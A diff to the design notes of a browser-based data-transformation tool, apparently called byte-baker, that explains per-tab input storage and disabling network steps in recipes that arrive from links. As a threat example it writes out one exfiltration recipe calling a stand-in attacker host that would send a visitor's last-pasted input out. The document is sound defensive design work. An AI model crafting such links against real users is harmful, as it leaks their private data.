@@ -209,9 +209,28 @@ changed by a condition. So `if contains("PK")`, `if is_base64` and
 `if (from_base64 | length | ...)` all work the same way.
 
 The AST is `serde`-serializable. The UI keeps it as its state and persists it
-(as DSL text) in the URL fragment and in localStorage. The input is saved in
-localStorage only (`byte-baker.input`, up to 1 MB; files as one char per
-byte), so it survives a reload but isn't part of the address bar's URL.
+(as DSL text) in the URL fragment and in localStorage. The input (up to 1 MB;
+files as one char per byte) is never in the address bar's URL.
+
+**Input belongs to the tab.** Each tab keeps its own recipe, input and
+network setting in sessionStorage (`byte-baker.tab.*`), so a reload brings
+them back and two tabs can work on different inputs. A page load counts as
+"this tab's own" only when sessionStorage has a recipe and the address bar's
+recipe (if any) prints the same; a share link (`#z=`) never does. Anything
+else — a link, a new tab, the same tab navigated to a different recipe —
+might carry someone else's recipe, so:
+
+- it gets the link's input or the sample, never a saved one. The last input
+  used anywhere (`byte-baker.input` in localStorage, written only when the
+  input changes) is offered by a "Restore last input" button, and only a
+  click brings it back;
+- network steps are off when the recipe has any (the "network" checkbox
+  starts unticked) and the Output pane says so, with an "Allow network"
+  button. The choice is kept for the tab.
+
+Otherwise a crafted link with `http_get("https://evil.example/{}")` and
+auto-run (on by default) would send off whatever the visitor last pasted:
+CORS stops a page reading the response, not the request going out.
 
 **Share links.** The Share button builds `#z=<data>`: JSON with the recipe,
 per-line flag, variables and (if "include input" is ticked, up to 1 MiB) the
